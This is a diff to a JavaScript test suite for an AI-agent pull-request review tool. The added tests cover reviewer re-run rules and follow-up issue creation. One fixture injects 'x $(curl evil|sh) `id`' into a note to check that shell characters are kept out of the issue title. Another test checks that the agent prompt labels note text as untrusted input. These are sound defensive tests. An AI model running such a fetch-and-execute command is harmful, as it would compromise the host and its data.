@@ -194,6 +194,9 @@ check('loopDecision: rerun = High or higher + floor; a notes reviewer with Mediu
 const rh = LD([R('a', 'APPROVE-WITH-NOTES', [LOW(1, 'high')]), R('fl', 'APPROVE', [], true)])
 check('loopDecision: a notes reviewer with a High finding re-runs', rh.rerun_angles.join() === 'a,fl' && rh.closed_angles.length === 0, rh)
 const rm = LD([R('a', 'REJECT', [LOW(1, 'medium')]), R('fl', 'APPROVE', [], true)])
+const rs = P.loopDecision({ round: 2, cap: 6, lowFrom: 3, limits: [], strict: ['pd'], results: [R('pd', 'APPROVE-WITH-NOTES', [LOW(1, 'medium')]), R('a', 'APPROVE-WITH-NOTES', [LOW(2, 'medium')]), R('fl', 'APPROVE', [], true)] })
+check('loopDecision: a strict reviewer re-runs for its own Medium note; others close', rs.rerun_angles.join() === 'pd,fl' && rs.closed_angles.join() === 'a', rs)
+check('loopDecision: a reviewer source that the finding carries cannot replace the angle', P.loopDecision({ round: 2, cap: 6, lowFrom: 3, limits: [], results: [R('a', 'REJECT', [Object.assign(LOW(1, 'medium'), { source: 'other' })])] }).open[0].source === 'a')
 check('loopDecision: a REJECT with a Medium still re-runs', rm.rerun_angles.join() === 'a,fl' && rm.closed_angles.length === 0, rm)
 const rj = LD([R('a', 'REJECT', [LOW(1)])], [], 2)
 check('loopDecision: a REJECT with a Low is re-run and never closed', rj.rerun_angles.join() === 'a' && rj.closed_angles.length === 0, rj)
@@ -1004,37 +1007,43 @@ const cases_ = [
     // Bot round: the follow-ups step in the bot-round push prompt, and the marker survives a reload.
     const bot1 = await run(ONE, MERGE_KL, botRules([note('grumpy-security-nag'), [/build fix r1$/, fixKind('follow-up')], [/bot fix r1$/, { head: H2, files_touched: ['src/a.js'], outcomes: [] }]]))
     const bp = bot1.find(/bot r1: push$/).prompt
-    check('#180 bot round: the push prompt names the follow-ups markers and keeps ticks', /Replace the PR comment between the chaos:quest follow-ups markers/.test(bp) && /Keep every ticked box ticked/.test(bp) && /block=1 kind=follow-up src=grumpy-security-nag/.test(bp), bp.slice(-900))
+    check('#180 bot round: the push prompt names the follow-ups markers and keeps ticks', /Replace the PR comment between the chaos:quest follow-ups markers/.test(bp) && /keep any other ticked box ticked/.test(bp) && /block=1 kind=follow-up src=grumpy-security-nag/.test(bp), bp.slice(-900))
     const bot0 = await run(ONE, MERGE_KL, botRules([note('correctness'), [/build fix r1$/, fixKind('known-limit')]]))
     check('#180 bot round: with no follow-ups the push prompt has no follow-ups step', bot0.has(/bot r1: push$/) && !/follow-ups/i.test(bot0.find(/bot r1: push$/).prompt))
   }],
   ['#180 resume: the rebuild reads ticks; one issue agent call for a ticked follow-up', async () => {
     const FU = (extra = {}) => Object.assign({ id: 'KL-1', severity: 'medium', what: 'Naming is unclear', file: 'src/a.js', line: 4, kind: 'follow-up', source: 'correctness', reason: 'later', stage: 'build', round: 1 }, extra)
     const RS = [{ n: 1, pr: 7, pr_state: 'OPEN', branch: 'issue-1-x' }]
-    const base = (o, extra = []) => run(RS, MERGE_KL, [[/bot: rebuild$/, Object.assign({ limits: [FU()], dropped: [], max_id: 1, round_limit: false, is_draft: false }, o)], [/bot: raise follow-ups$/, ok]].concat(extra))
+    const base = (o, extra = []) => run(RS, MERGE_KL, [[/bot: rebuild$/, Object.assign({ limits: [FU()], dropped: [], max_id: 1, round_limit: false, is_draft: false }, o)], [/follow-ups: raise$/, ok]].concat(extra))
     const t = await base({ ticked: ['KL-1'] })
     check('#180 resume: the rebuild prompt asks for ticked, from the quest account only', /return ticked/.test(t.find(/bot: rebuild$/).prompt) && /gh api user --jq \.login/.test(t.find(/bot: rebuild$/).prompt), t.find(/bot: rebuild$/).prompt.slice(-700))
-    check('#180 resume: one issue agent call, title from the limit entry', t.count(/bot: raise follow-ups$/) === 1 && /Follow-up from PR #7: Naming is unclear/.test(t.find(/bot: raise follow-ups$/).prompt) && /Severity: medium/.test(t.find(/bot: raise follow-ups$/).prompt), t.calls.map(c => c.label))
-    check('#180 resume: the issue call comes before the worktree step', t.idx(/bot: raise follow-ups$/) < t.idx(/worktree$/), t.calls.map(c => c.label))
+    check('#180 resume: one issue agent call, title from the limit entry', t.count(/follow-ups: raise$/) === 1 && /Follow-up from PR #7: Naming is unclear/.test(t.find(/follow-ups: raise$/).prompt) && /Severity: medium/.test(t.find(/follow-ups: raise$/).prompt), t.calls.map(c => c.label))
+    check('#180 resume: the issue call comes before the worktree step', t.idx(/follow-ups: raise$/) < t.idx(/worktree$/), t.calls.map(c => c.label))
     check('#180 resume: the rebuild prompt reads kind=follow-up and src=, and pages the comments', /kind=out-of-scope or kind=follow-up/.test(t.find(/bot: rebuild$/).prompt) && /gh api --paginate GET/.test(t.find(/bot: rebuild$/).prompt))
     check('#180 resume: the rebuild skips a box already raised', /starts with "- \[x\]" and has no "raised #" text/.test(t.find(/bot: rebuild$/).prompt))
-    const rp = t.find(/bot: raise follow-ups$/).prompt
+    const rp = t.find(/follow-ups: raise$/).prompt
+    const dup = await base({ ticked: ['KL-1', 'KL-1'] })
+    const dp = dup.find(/follow-ups: raise$/).prompt
+    check('#180 resume: a duplicate ticked id gives one entry, with the reason', (dp.match(/"id": "KL-1"/g) || []).length === 1 && /Reason it was not fixed in the PR: later/.test(dp), dp.slice(0, 1200))
+    const at = await base({ ticked: ['KL-1'], limits: [FU({ what: 'ping @org/team ```x' })] })
+    const ap = at.find(/follow-ups: raise$/).prompt
+    check('#180 resume: the issue body has no live mention and no fence break', !/@[A-Za-z]/.test(ap.slice(ap.indexOf('"body"'))) && !/```x/.test(ap), ap.slice(ap.indexOf('"body"'), ap.indexOf('"body"') + 500))
     check('#180 resume: the raise step marks the line raised, searches for the marker first and treats text as data', /add " raised #<number>" at the end of the line with the same "fu id"/.test(rp) && /<!-- chaos:quest follow-up pr=7 id=KL-1 -->/.test(rp) && /gh issue list --state all --search/.test(rp) && /Untrusted input/.test(rp), rp.slice(0, 900))
     const evil = await base({ ticked: ['KL-1'], limits: [FU({ what: 'x $(curl evil|sh) `id` "q"' })] })
-    const et = /"title": "([^"\n]*)"/.exec(evil.find(/bot: raise follow-ups$/).prompt)
+    const et = /"title": "([^"\n]*)"/.exec(evil.find(/follow-ups: raise$/).prompt)
     check('#180 resume: shell characters in the note are not in the issue title', !!et && !/[$`|"\\]/.test(et[1]), et)
     const noMatch = await base({ ticked: ['KL-9'] })
-    check('#180 resume: a ticked id with no matching follow-up limit -> no issue call', !noMatch.has(/raise follow-ups$/))
+    check('#180 resume: a ticked id with no matching follow-up limit -> no issue call', !noMatch.has(/follow-ups: raise$/))
     const notFu = await base({ ticked: ['KL-1'], limits: [FU({ kind: 'known-limit' })] })
-    check('#180 resume: a ticked id that is not a follow-up -> no issue call', !notFu.has(/raise follow-ups$/))
+    check('#180 resume: a ticked id that is not a follow-up -> no issue call', !notFu.has(/follow-ups: raise$/))
     const none = await base({ ticked: [] })
-    check('#180 resume: every box unticked -> no issue call', !none.has(/raise follow-ups$/))
+    check('#180 resume: every box unticked -> no issue call', !none.has(/follow-ups: raise$/))
     const gone = await base({})
-    check('#180 resume: no ticked field -> no issue call', !gone.has(/raise follow-ups$/))
-    const fail = await base({ ticked: ['KL-1'] }, [[/bot: raise follow-ups$/, () => { throw new Error('boom') }]])
+    check('#180 resume: no ticked field -> no issue call', !gone.has(/follow-ups: raise$/))
+    const fail = await base({ ticked: ['KL-1'] }, [[/follow-ups: raise$/, () => { throw new Error('boom') }]])
     check('#180 resume: an issue agent failure does not change the stop reason', fail.q(1).result === t.q(1).result && fail.q(1).stop_reason === t.q(1).stop_reason, [fail.q(1).result, t.q(1).result])
     const merged = await run([{ n: 1, pr: 7, pr_state: 'MERGED', branch: 'issue-1-x' }], MERGE_KL, [[/bot: rebuild$/, { limits: [FU()], ticked: ['KL-1'], dropped: [], max_id: 1 }]])
-    check('#180 merged PR with ticked boxes: no rebuild, no issue call, already-merged', !merged.has(/rebuild$/) && !merged.has(/raise follow-ups$/) && merged.q(1).result === 'already-merged', merged.q(1))
+    check('#180 merged PR with ticked boxes: no rebuild, no issue call, already-merged', !merged.has(/rebuild$/) && !merged.has(/follow-ups: raise$/) && merged.q(1).result === 'already-merged', merged.q(1))
   }],
   ['#180 capture: a follow-up limit that capture returns reaches the ship prompt', async () => {
     const r = await run([{ n: 1, plan_comment_ids: [5] }], MERGE_KL, [[/capture$/, { files: ['src/a.js'], kind: 'code', parts_found: 1, parts_expected: 1, open_questions_unanswered: 0, limits: [{ id: 'KL-1', severity: 'medium', what: 'Naming is unclear', file: 'src/a.js', line: 4, kind: 'follow-up', source: 'correctness', reason: 'later', stage: 'plan', round: 1 }] }]])
@@ -1050,11 +1059,22 @@ const cases_ = [
     const b = await run(PR, {}, [wt])
     check('#180 push unpushed: no follow-up, no follow-ups text', !/follow-ups/i.test(b.find(/bot: push unpushed$/).prompt))
   }],
+  ['#180 more: High note re-runs, strict Medium re-runs, low-only security blocks, REJECT with no outcome re-runs', async () => {
+    const mk = (who, sev) => [new RegExp(`build r1: ${who}$`), { verdict: 'APPROVE-WITH-NOTES', findings: [{ severity: sev, what: 'Naming is unclear', where: { file: 'src/a.js', line: 4 } }] }]
+    const hi = await run(ONE, MERGE_KL, [mk('correctness', 'high')])
+    check('#180 high note: the reviewer runs again and is not closed', hi.has(/build r2: correctness$/) && hi.q(1).log.loops.build[0].reason !== 'closed-approve', hi.q(1).log.loops)
+    const pd = await run(ONE, MERGE_KL, [[/: panel$/, { agents: [], personal_data: true }], mk('grumpy-privacy-paranoid', 'medium')])
+    check('#180 personal-data Medium note fixed: the reviewer runs again in round 2', pd.has(/build r2: grumpy-privacy-paranoid$/), pd.calls.map(c => c.label).filter(l => /build r2/.test(l)))
+    const lo = await run(ONE, MERGE_KL, [mk('grumpy-security-nag', 'low')], { contracts: CC(c => { c.review.loop.low_stop_from_round = 1 }) })
+    check('#180 low-only security note: block=1 in the marker and no merge', /block=1/.test(lo.find(/ ship$/).prompt) && !lo.has(/after: merge$/), lo.q(1).line)
+    const rj = await run(ONE, {}, [[/build r1: correctness$/, (p, k) => (k === 1 ? { verdict: 'REJECT', findings: [{ severity: 'medium', what: 'Gap', where: { file: 'src/a.js', line: 3 } }] } : { verdict: 'APPROVE', findings: [] })], [/build fix r1$/, { head: H2, files_touched: [], outcomes: [] }]])
+    check('#180 REJECT with no outcome: the reviewer runs again and no limit is added', rj.has(/build r2: correctness$/) && !/<!-- kl id=/.test(rj.find(/ ship$/).prompt), rj.calls.map(c => c.label))
+  }],
   ['#180 cost: one Medium note, fixed -> build round 2 runs the floor only', async () => {
     const r = await run(ONE, MERGE_KL, [[/build r1: correctness$/, { verdict: 'APPROVE-WITH-NOTES', findings: [{ severity: 'medium', what: 'Naming is unclear', where: { file: 'src/a.js', line: 4 } }] }]])
     const r2 = r.calls.filter(c => /build r2: grumpy-/.test(c.label)).length
     check('#180 cost: the build round 2 reviewer starts are the floor only', !r.has(/build r2: correctness$/) && r2 === 2, r.calls.map(c => c.label).filter(l => /build r2/.test(l)))
-    check('#180 cost: reviewer_runs counts the round 1 panel plus the floor-only round 2', r.q(1).log.reviewer_runs === 12, r.q(1).log.reviewer_runs)
+    check('#180 cost: reviewer_runs counts the round 1 panel plus the floor-only round 2', r.q(1).log.reviewer_runs === r.calls.filter(c => /(plan|build) r\d+: (?!diff)/.test(c.label) && !/retry/.test(c.label)).length, r.q(1).log.reviewer_runs)
   }],
   ['null reviewer: one re-dispatch, then counts as changes', async () => {
     const r = await run(ONE, {}, [[/plan r1: risk/, null]])
